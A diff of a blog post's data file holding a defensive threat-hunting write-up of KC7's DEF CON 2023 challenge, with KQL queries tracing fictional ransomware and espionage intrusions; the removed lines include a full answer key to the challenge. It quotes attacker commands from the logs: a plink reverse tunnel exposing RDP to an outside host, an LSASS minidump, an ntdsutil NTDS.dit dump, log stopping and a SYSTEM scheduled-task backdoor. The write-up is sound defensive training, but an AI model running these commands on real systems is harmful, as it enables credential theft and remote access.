@@ -4,173 +4,186 @@
 window.PL1_POSTS.push({
   slug: "defcon2023-writeup-impossible-identity-crisis",
   title: "DefCon 2023 Write-Up: An Impossible Identity Crisis",
-  subtitle: "Full walkthrough of the DEF CON 2023 KC7 expert module: unwinding a 164-host BitLocker ransomware wave and a stealth password-spray espionage intrusion in parallel. This challenge's difficulty is `Don't Bother` and is expected to take 10h+ hours to solve for an experienced analyst.",
+  subtitle: "Unwinding two overlapping intrusions at once: why loud BitLocker ransomware across 164 hosts was only half the story, and how behavioral KQL hunting uncovered a quiet Domain Admin compromise underneath.",
   date: "2026-12-15",
-  readTime: "18 min read",
+  readTime: "16 min read",
   category: ["THREAT HUNTING", "WRITE-UP"],
   mitre: ["T1566.002", "T1110.003", "T1003.001", "T1003.003", "T1053.005", "T1486"],
-  summary: "Complete tracing of a 336-email BitLocker ransomware campaign alongside a Volt Typhoon-style Domain Admin and R&D exfiltration intrusion.",
+  summary: "Walking through the investigation methodology behind KC7's DEF CON 2023 challenge: expanding phishing infrastructure via PassiveDNS, then filtering out noisy WMI logs to catch silent LSASS and NTDS.dit theft.",
   sections: [
     {
-      id: "scenario-and-kql-warmup",
-      heading: "01. Scenario & Section 1 KQL Warmup",
+      id: "two-adversaries-trap",
+      heading: "01. The Incident Response Trap: Two Adversaries at Once",
       blocks: [
         {
           type: "p",
-          text: "Built for **DEF CON 2023**, KC7's **MCJ Walker: An Impossible Identity Crisis** drops you into the year **2323** inside post-apocalyptic Washington, D.C., defending the **Madam C.J. Walker Manufacturing Company** (`mcjwalker.com`, `1,867` employees). Behind the `CJWalker` database (`kc7001.eastus/CJWalker`, 9 log tables), two separate adversaries are operating at the same time: a loud BitLocker ransomware crew and a stealthy espionage group hunting MCJ Walker's secret *Scooter Energy Research* program."
+          text: "KC7's DEF CON 2023 scenario (**Madam C.J. Walker Manufacturing Company**, `mcjwalker.com`, `1,867` employees inside the `CJWalker` database) models a classic SOC headache: **two unrelated intrusions happening in the same week**. One crew detonates BitLocker ransomware across more than a hundred machines. The other crew quietly sprays passwords, steals Domain Admin credentials, and exfiltrates R&D files."
         },
         {
           type: "p",
-          text: "Section 1 (`A QUICK KQL 101`, 9/9 questions) warms up core KQL joins and aggregations across `Employees`, `Email`, `OutboundNetworkEvents`, and `PassiveDns`: confirming `1,867` employees, identifying `Shirley Jackson` at `10.10.0.1`, counting `46` emails to `Wayne Sutton`, `6,017` distinct senders at `scavengers-r-us.org`, `61` URLs visited by `Patricia Robinson`, `60` PassiveDns domains containing `power`, `196.98.239.46` for `critical-power.net`, and `369` unique URLs browsed by employees named `Karen`."
-        },
-        {
-          type: "code",
-          language: "kql",
-          title: "s1_kql_warmup_pivots.kql",
-          code: `// Quick entity-to-telemetry pivots from Section 1
-Employees
-| where ip_addr == "10.10.0.1"
-| project name, username, role, hostname
-
-let ips = Employees | where name has "Karen" | distinct ip_addr;
-OutboundNetworkEvents
-| where src_ip in (ips)
-| summarize unique_urls = dcount(url)`
+          text: "In a real incident, the loud ransomware eats 100% of the team's oxygen. The point of this walkthrough isn't just listing answers, it is showing how to unwind the ransomware methodically first, then step back and hunt for signals that don't belong to the ransomware crew."
         }
       ]
     },
     {
-      id: "section-3-rage-in-apocalypse",
-      heading: "02. Section 3: Rage in the Apocalypse (BitLocker Ransomware)",
+      id: "unwinding-bitlocker",
+      heading: "02. Unwinding the BitLocker Wave Back to Patient Zero",
       blocks: [
         {
           type: "p",
-          text: "The loud incident begins on `2323-07-31T12:26:52Z` when **`XOGC-DESKTOP`** (owned by Warehouse Supervisor **`Dan Haley`**, `dahaley`, `10.10.2.24`) modifies **`HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE`** (`RecoveryKeyMessage`) with a BitLocker ransom note pointing to **`killmonger@onionmail.org`**. Over the next 3.5 hours until `2323-07-31T15:56:33Z` (`SZZA-MACHINE`), **`164`** employees/hosts see the ransom message, accompanied by `net stop eventlog /y` and `Install-WindowsFeature BitLocker`."
+          text: "When 164 machines suddenly show a BitLocker recovery screen saying `Your drives are Encrypted! Contact us immediately: killmonger@onionmail.org`, you already have your first search string. Querying `ProcessEvents` for `RecoveryKeyMessage` (or the registry path `HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE`) lets you scope the blast radius (`164` unique hosts between `2323-07-31T12:26:52Z` and `2323-07-31T15:56:33Z`) and immediately find patient zero by sorting ascending."
         },
         {
           type: "p",
-          text: "Rewinding five days to `2323-07-26` uncovers how the attackers staged access on `XOGC-DESKTOP`: they ran `plink.exe -N -T -R 0.0.0.0:1251:127.0.0.1:3389 102.17.151.174 -P 22 -l forward -pw Socks@123 -no-antispoof` (`102.17.151.174`, password `Socks@123`), and moved a malicious `dllhost.exe` (`e3eac25c3beb77ffed609c53b447a81ec8a0e20fb94a6442a51d72ca9e6f7cd2`, detected by Fortinet on VirusTotal as **`Riskware/Frp`**, Fast Reverse Proxy) into `C:\\ProgramData\\Microsoft\\Windows\\DllHost\\`."
-        },
-        {
-          type: "p",
-          text: "Seconds before `dllhost.exe` appeared (`2323-07-26 12:10:15Z`), Dan Haley downloaded **`Renewable_Energy_Investment.docx`** (`31beba2309b31bf6523431e5f8859ce33cb889d10e02ad93ce7cb25fa6368ec7`) from `https://renewableenergy.com/public/share/published/Renewable_Energy_Investment.docx` via an email sent at **`2323-07-26T11:47:24Z`** from **`org_competition@yandex.com`** (`reply_to`: **`org@yandex.com`**) with subject **`[EXTERNAL] FW: Critical: Energy Supply Chain Disruption Alert.`** (`17` targets in that wave). Pivoting across `org@yandex.com` (`115` users), its 9 linked domains (`134` users, `9` distinct subjects, least-used domain **`energy-power.net`**), and **`12`** co-hosted `PassiveDns` sibling domains exposes the full phishing campaign: **`336`** total emails sent, **`305`** allowed (`241` CLEAN + `64` SUSPICIOUS), and **`305`** file downloads across `301` hosts."
+          text: "The earliest host hit was **`XOGC-DESKTOP`**, owned by Warehouse Supervisor **Dan Haley** (`dahaley`, `10.10.2.24`). Now the question shifts: *how long were they on `XOGC-DESKTOP` before detonation?* Pulling all `ProcessEvents` and `FileCreationEvents` on `XOGC-DESKTOP` across the prior week reveals the entire pre-ransomware staging timeline."
         },
         {
           type: "code",
           language: "kql",
-          title: "s3_ransomware_and_phishing_expansion.kql",
-          code: `// Scope BitLocker ransom note impact and earliest/latest timestamps
+          title: "01_patient_zero_timeline.kql",
+          code: `// 1. Scope the ransomware wave and isolate the earliest affected host
 ProcessEvents
 | where process_commandline has "RecoveryKeyMessage"
 | summarize hosts = dcount(hostname), first = min(timestamp), last = max(timestamp)
 
-// Expand phishing infrastructure via reply_to -> domains -> PassiveDns siblings
-let doms = Email
-| where sender == "org@yandex.com" or reply_to == "org@yandex.com"
-| extend d = tostring(parse_url(link).Host)
-| where isnotempty(d)
-| distinct d;
-let ips = PassiveDns | where domain == "energy-power.net" | distinct ip;
-PassiveDns | where ip in (ips) | summarize dcount(domain), make_set(domain)`
+// 2. Rewind the timeline on patient zero (XOGC-DESKTOP) to see pre-detonation prep
+ProcessEvents
+| where hostname == "XOGC-DESKTOP"
+| project timestamp, parent_process_name, process_name, process_commandline
+| order by timestamp asc`
+        },
+        {
+          type: "p",
+          text: "Reading `XOGC-DESKTOP` from top to bottom tells a clear story. On `2323-07-31`, right around detonation, the actor killed logging (`net stop eventlog /y`) and enabled the BitLocker feature (`ADD-WindowsFeature BitLocker -Restart`). Five days earlier, on `2323-07-26`, they staged persistence and remote access: creating `C:\\ProgramData\\Microsoft\\Windows\\DllHost\\`, dropping a masqueraded `dllhost.exe` (`e3eac25c...7cd2`, which VirusTotal / Fortinet flags as **`Riskware/Frp`**, Fast Reverse Proxy), and running `plink.exe` (`-R 0.0.0.0:1251:127.0.0.1:3389 102.17.151.174 -P 22 -l forward -pw Socks@123`) to expose RDP over an SSH tunnel."
+        },
+        {
+          type: "p",
+          text: "Looking in `FileCreationEvents` on `XOGC-DESKTOP` just seconds before `dllhost.exe` appeared (`2323-07-26 12:10:15Z`) shows Dan Haley's browser downloading **`Renewable_Energy_Investment.docx`** (`31beba23...8ec7`). Checking `OutboundNetworkEvents` for `10.10.2.24` gives the exact download URL (`https://renewableenergy.com/public/share/published/Renewable_Energy_Investment.docx`), which hands us our pivot into `Email`."
         }
       ]
     },
     {
-      id: "section-2-ghost-in-the-wire",
-      heading: "03. Section 2: Ghost in the Wire (Stealth Espionage & Domain Admin Compromise)",
+      id: "scoping-phishing-infra",
+      heading: "03. Scoping the Phishing Infrastructure (Iterative Pivoting)",
       blocks: [
         {
           type: "p",
-          text: "While the noisy BitLocker wave grabs attention, Section 2 reveals a separate stealth intrusion targeting MCJ Walker's *Scooter Energy Research* project. Searching `ProcessEvents` for Base64-encoded PowerShell (`-enc`) exposes a two-stage collection and exfiltration chain executed on `2323-07-30` across **`4`** R&D Directors' machines (`IYIP-DESKTOP` / Shirley Jackson, `JP0X-DESKTOP` / Annie Easley, `JIRM-MACHINE` / Charles Drew, and `9A2B-MACHINE` / Benjamin Banneker): copying `*.docx,*.ppt,*.pdf,*.xlsx` into `C:\\ScooterEnergyResearch`, compressing into **`ScooterEnergyResearch.zip`**, and emailing it via an obfuscated `[ChaR[]]` `Send-MailMessage` command with subject **`Game Set Match`**."
+          text: "Finding one lure email (`2323-07-26T11:47:24Z`, sender `org_competition@yandex.com`, subject `[EXTERNAL] FW: Critical: Energy Supply Chain Disruption Alert.`, sent to `17` people) is only the tip of the iceberg. If you stop after blocking `org_competition@yandex.com`, you miss the rest of the campaign."
         },
         {
           type: "p",
-          text: "Persistence across victims relied on an hourly SYSTEM scheduled task (`schtasks /create /sc hourly /tn \"IsThisYourKing\" /tr \"C:\\\\Windows\\\\Temp\\\\ggwp.exe\" /ru SYSTEM`). Tracing how the actor reached the R&D hosts leads straight to **`DOMAIN_CONTROLLER_01`**, where **`teberry_domain_admin`** (Teresa Berry's Domain Admin account) ran **`ntdsutil \"ac i ntds \"ifm\" \"create full C:\\Windows\\Temp\\Ntds_dit\" q q`** at **`2323-07-30T15:29:43Z`** to dump Active Directory credentials."
-        },
-        {
-          type: "p",
-          text: "Working backward shows how `teberry_domain_admin` was stolen: Teresa Berry had previously RDP'd into Sales Rep **`jodrahota`**'s workstation (`XCMX-MACHINE`) on `2323-06-11`, leaving her Domain Admin token in LSASS memory. On `2323-07-26`, the attackers compromised `jodrahota` and dumped LSASS via `comsvc.dll, Minidump 552 C:\\Windows\\Temp\\host.dmp full`. Four days later (`2323-07-30 14:46:26Z`), they pivoted from another already-compromised host (`9Z3U-DESKTOP`, `10.10.3.98`, owned by **`biharrell`**) to RDP into `DOMAIN_CONTROLLER_01` as `teberry_domain_admin`. And where did initial access come from? A distributed **`Password Spray`** against `MAIL-SERVER01` using a uniform macOS Firefox 69 User-Agent, targeting **`718`** accounts and compromising **`46`** of them, including `biharrell` on **`2323-06-22T11:33:58Z`**."
+          text: "The trick is **iterative pivoting** across different indicator types. First, check the email headers: `reply_to` is `org@yandex.com`, which jumps our victim scope from `17` employees to `115`. Next, extract every domain from the links inside those `org@yandex.com` emails (`parse_url(link).Host`), and search `Email` for *any* sender using those `9` domains (`134` employees across `9` subjects). Finally, take the least-used domain (`energy-power.net`), look up its IPs in `PassiveDns` (`205.189.134.79` and `220.179.84.178`), and pull all **12** co-hosted sibling domains."
         },
         {
           type: "code",
           language: "kql",
-          title: "s2_espionage_domain_admin_and_spray.kql",
-          code: `// Trace DC NTDS.dit dumping and the pivot workstation (biharrell -> DOMAIN_CONTROLLER_01)
-ProcessEvents
-| where hostname == "DOMAIN_CONTROLLER_01" and process_commandline has "ntdsutil"
-| project timestamp, username, process_commandline
+          title: "02_iterative_phishing_expansion.kql",
+          code: `// Step A: Pivot from reply_to -> unique link domains -> all emails using those domains
+let doms = Email
+| where sender == "org@yandex.com" or reply_to == "org@yandex.com"
+| extend host = tostring(parse_url(link).Host)
+| where isnotempty(host)
+| distinct host;
+Email
+| extend host = tostring(parse_url(link).Host)
+| where host in (doms)
+| summarize recipients = dcount(recipient), subjects = dcount(subject)
 
-AuthenticationEvents
-| where hostname == "DOMAIN_CONTROLLER_01" and username == "teberry_domain_admin"
-| join kind=inner (Employees | project ip_addr, username, name, hostname) on $left.src_ip == $right.ip_addr
-
-// Measure distributed Password Spray scope by its signature User-Agent
-AuthenticationEvents
-| where user_agent == "Mozilla/5.0 (Macintosh; Intel Mac OS X 10.14; rv:69.0) Gecko/20100101 Firefox/69.0"
-| summarize targeted = dcount(username), compromised = dcountif(username, result == "Successful Login")`
+// Step B: Pivot via PassiveDns on the rarest domain to catch sibling infrastructure
+let ips = PassiveDns | where domain == "energy-power.net" | distinct ip;
+PassiveDns
+| where ip in (ips)
+| summarize sibling_domains = dcount(domain), domains = make_set(domain)`
+        },
+        {
+          type: "p",
+          text: "Combining all senders, `reply_to` addresses, co-hosted domains, and `.docx` attachment names reveals the true size of the BitLocker crew's campaign: **336** total phishing emails across 5 sender/reply-to accounts, **305** allowed past the mail gateway (`241` CLEAN + `64` SUSPICIOUS), and **305** file downloads across `301` hosts."
         }
       ]
     },
     {
-      id: "complete-answer-reference",
-      heading: "04. Complete Verified Answer Reference (58/58)",
+      id: "hunting-ghost-in-the-wire",
+      heading: "04. Hunting the Quiet Intrusion (Filtering Out Noise)",
       blocks: [
         {
+          type: "p",
+          text: "Now step back: what if there is another actor in the network who never dropped a ransom note? To find a quiet intrusion, you hunt **attacker behaviors** rather than ransomware IOCs. One reliable place to start is encoded PowerShell (`-enc`) in `ProcessEvents`."
+        },
+        {
+          type: "p",
+          text: "When you query `ProcessEvents | where process_commandline has \"-enc\"`, you immediately hit a wall of legitimate admin telemetry (`Invoke-WmiMethod -ComputerName ...`, Base64 starting with `SW52b2tlLVdtaU1ldGhvZC`). That is normal in real environments: **exclude the known benign pattern** instead of abandoning the query. Once you filter that WMI noise out, two glaring commands jump off the screen across **4** R&D Directors' workstations (`IYIP-DESKTOP`, `JP0X-DESKTOP`, `JIRM-MACHINE`, `9A2B-MACHINE`)."
+        },
+        {
+          type: "code",
+          language: "kql",
+          title: "03_hunt_encoded_powershell_and_schtasks.kql",
+          code: `// Filter out repetitive benign WMI noise to expose stealthy encoded PowerShell
+ProcessEvents
+| where process_commandline has "-enc"
+| where not(process_commandline has "SW52b2tlLVdtaU1ldGhvZCAtQ29tcHV0ZXJOYW1l")
+| summarize hits = count(), hosts = make_set(hostname) by process_commandline
+
+// Hunt unusual scheduled tasks across the fleet (not tied to DllHost/BitLocker)
+ProcessEvents
+| where process_name =~ "schtasks.exe"
+| summarize hits = count(), hosts = dcount(hostname) by process_commandline`
+        },
+        {
+          type: "p",
+          text: "Decoding those PowerShell blobs exposes the silent espionage mission on `2323-07-30`: first, `Get-ChildItem ... Copy-Item` swept every `.docx`, `.ppt`, `.pdf`, and `.xlsx` into `C:\\ScooterEnergyResearch`; second, `Compress-Archive` packed them into **`ScooterEnergyResearch.zip`**; third, a double-obfuscated `[ChaR[]]` array built a `Send-MailMessage` command with subject **`Game Set Match`** to mail the zip out. Alongside that, the scheduled-task hunt surfaces an hourly SYSTEM backdoor (`schtasks /create /sc hourly /tn \"IsThisYourKing\" /tr \"C:\\\\Windows\\\\Temp\\\\ggwp.exe\" /ru SYSTEM`)."
+        }
+      ]
+    },
+    {
+      id: "dc-dump-lsass-and-spray",
+      heading: "05. Connecting the Dots: DC Dump, LSASS Theft, and Password Spray",
+      blocks: [
+        {
+          type: "p",
+          text: "Once you find `ScooterEnergyResearch.zip` on four separate R&D Directors' machines, ask yourself: *how did the actor gain access to all four directors?* That usually points to a Domain Controller compromise. Checking `ProcessEvents` on `DOMAIN_CONTROLLER_01` confirms it immediately: at **`2323-07-30T15:29:43Z`**, **`teberry_domain_admin`** ran `ntdsutil \"ac i ntds \"ifm\" \"create full C:\\Windows\\Temp\\Ntds_dit\" q q` to dump Active Directory credentials."
+        },
+        {
+          type: "p",
+          text: "Here is a subtle trap when tracing credential theft: **where an account logged in from is not always where its password was stolen.** Checking `AuthenticationEvents` on `DOMAIN_CONTROLLER_01` shows `teberry_domain_admin` logged in via RDP from `10.10.3.98` (`9Z3U-DESKTOP`, owned by **`biharrell`**). Yet there was no LSASS dump on `9Z3U-DESKTOP`. To find where `teberry_domain_admin` was *harvested*, you join `Minidump` events against historical `domain_admin` logins. That points to **`XCMX-MACHINE`** (`jodrahota`): Teresa Berry had RDP'd onto that sales workstation back on `2323-06-11`, and the attackers dumped LSASS (`comsvc.dll, Minidump 552 C:\\Windows\\Temp\\host.dmp full`) there on `2323-07-26`."
+        },
+        {
+          type: "code",
+          language: "kql",
+          title: "04_trace_da_theft_and_initial_spray.kql",
+          code: `// 1. Find where teberry_domain_admin logged in FROM (pivot workstation)
+AuthenticationEvents
+| where hostname == "DOMAIN_CONTROLLER_01" and username == "teberry_domain_admin"
+| join kind=inner (Employees | project ip_addr, username, name, hostname) on $left.src_ip == $right.ip_addr
+
+// 2. Find where teberry_domain_admin was STOLEN (correlate LSASS dumps with prior DA sessions)
+let dumps = ProcessEvents | where process_commandline has "Minidump" | project dump_ts = timestamp, hostname, victim_user = username;
+AuthenticationEvents
+| where username has "domain_admin"
+| join kind=inner dumps on hostname
+| project login_ts = timestamp, dump_ts, hostname, victim_user, username
+
+// 3. Trace biharrell's initial compromise back to the Password Spray User-Agent
+AuthenticationEvents
+| where user_agent == "Mozilla/5.0 (Macintosh; Intel Mac OS X 10.14; rv:69.0) Gecko/20100101 Firefox/69.0"
+| summarize targeted = dcount(username), compromised = dcountif(username, result == "Successful Login")`
+        },
+        {
+          type: "p",
+          text: "Finally, checking `AuthenticationEvents` for how the attacker first got onto `biharrell`'s account takes us to **`2323-06-22T11:33:58Z`** on `MAIL-SERVER01` (`src_ip = 176.191.116.208`). Looking at that login's `user_agent` (`Mozilla/5.0 (Macintosh; Intel Mac OS X 10.14; rv:69.0) Gecko/20100101 Firefox/69.0`) uncovers a month-long distributed **`Password Spray`** targeting **718** accounts and compromising **46** of them."
+        },
+        {
           type: "table",
-          headers: ["Section", "Question Focus", "Verified Answer"],
+          headers: ["Intrusion Track", "Initial Access", "Key Pivot / Tooling", "Final Impact"],
           rows: [
-            [
-              "S1 Q1 to Q9",
-              "Warmup (`done`, company size, Shirley Jackson, Wayne Sutton, scavengers-r-us, Patricia, power domains, 196. IP, Karen URLs)",
-              "`done`, `1867`, `Shirley Jackson`, `46`, `6017`, `61`, `60`, `196.98.239.46`, `369`"
-            ],
-            [
-              "S3 Q1 to Q8",
-              "Ransom contact, FVE key, host count, first/last note, host/owner/role",
-              "`killmonger@onionmail.org`, `HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE`, `164`, `2323-07-31T12:26:52Z`, `2323-07-31T15:56:33Z`, `XOGC-DESKTOP`, `Dan Haley`, `Warehouse Supervisor`"
-            ],
-            [
-              "S3 Q9 to Q12",
-              "BitLocker install, eventlog stop, DllHost mkdir/move",
-              "`ADD-WindowsFeature BitLocker -Restart`, `net stop eventlog /y`, `mkdir ...\\DllHost\\`, `move /Y dllhost.exe ...`"
-            ],
-            [
-              "S3 Q13 to Q18",
-              "Plink IP & password, dllhost SHA256, lure docx & SHA256, Fortinet VT verdict",
-              "`102.17.151.174`, `Socks@123`, `e3eac25c...7cd2`, `Renewable_Energy_Investment.docx`, `31beba23...8ec7`, `Riskware/Frp`"
-            ],
-            [
-              "S3 Q19 to Q26",
-              "Download URL, domain, email timestamp, sender, subject, wave count, exact subject count, reply_to",
-              "`https://renewableenergy.com/.../Renewable_Energy_Investment.docx`, `renewableenergy.com`, `2323-07-26T11:47:24Z`, `org_competition@yandex.com`, `[EXTERNAL] FW: Critical: Energy Supply Chain Disruption Alert.`, `17`, `17`, `org@yandex.com`"
-            ],
-            [
-              "S3 Q27 to Q34",
-              "org@yandex targets, domain targets, subjects, rarest domain, PassiveDns siblings, total sent, allowed, downloaded",
-              "`115`, `134`, `9`, `energy-power.net`, `12`, `336`, `305`, `305`"
-            ],
-            [
-              "S2 Q1 to Q5",
-              "Exfil archive, R&D hosts, gather cmd, compress cmd, exfil email subject",
-              "`ScooterEnergyResearch.zip`, `4`, `Get-ChildItem ... Copy-Item`, `Compress-Archive ...`, `Game Set Match`"
-            ],
-            [
-              "S2 Q6 to Q10",
-              "Persistence task, NTDS dump cmd, DC admin, LSASS pivot user, compromise time",
-              "`schtasks ... \"IsThisYourKing\" ... ggwp.exe`, `ntdsutil \"ac i ntds \"ifm\" ...`, `teberry_domain_admin`, `jodrahota`, `2323-07-30T15:29:43Z`"
-            ],
-            [
-              "S2 Q11 to Q15",
-              "Initial access attack, targeted accounts, compromised accounts, DC pivot owner, biharrell compromise time",
-              "`Password Spray`, `718`, `46`, `biharrell`, `2323-06-22T11:33:58Z`"
-            ]
+            ["Track 1: BitLocker Crew", "336 phishing emails (`org@yandex.com` + 12 co-hosted domains, 305 downloads)", "`Renewable_Energy_Investment.docx` -> `dllhost.exe` (`Riskware/Frp`) + `plink.exe` (`102.17.151.174`)", "`net stop eventlog /y` + `RecoveryKeyMessage` (`killmonger@onionmail.org`) across 164 hosts"],
+            ["Track 2: Stealth Espionage", "Distributed `Password Spray` on `MAIL-SERVER01` (718 targeted, 46 compromised)", "`jodrahota` LSASS dump -> `teberry_domain_admin` -> `biharrell` pivot to `DOMAIN_CONTROLLER_01` (`ntdsutil`)", "`IsThisYourKing` (`ggwp.exe`) persistence + `ScooterEnergyResearch.zip` exfil (`Game Set Match`) from 4 R&D Directors"]
           ]
         },
         {
           type: "callout",
           variant: "tip",
-          label: "DEFENSIVE TAKEAWAY",
-          text: "Noisy ransomware is often either a smokescreen or a separate crew taking advantage of weak hygiene. Tiered admin isolation (never RDP'ing Domain Admins onto standard sales workstations like `XCMX-MACHINE`), MFA on all externally reachable mail accounts to stop password sprays, and hunting obfuscated PowerShell (`-enc` and `ChaR[]` assembly) shut down the silent espionage chain early."
+          label: "KEY TAKEAWAYS",
+          text: "First, never let Domain Admins RDP onto standard user workstations (`XCMX-MACHINE`), or credential residue in LSASS will turn one compromised sales laptop into a domain-wide breach weeks later. Second, MFA on external mail stops low-and-slow password sprays cold. Third, always test behavioral hypotheses (encoded PowerShell, unusual scheduled tasks) even when an obvious ransomware incident is already keeping you busy."
         }
       ]
     }
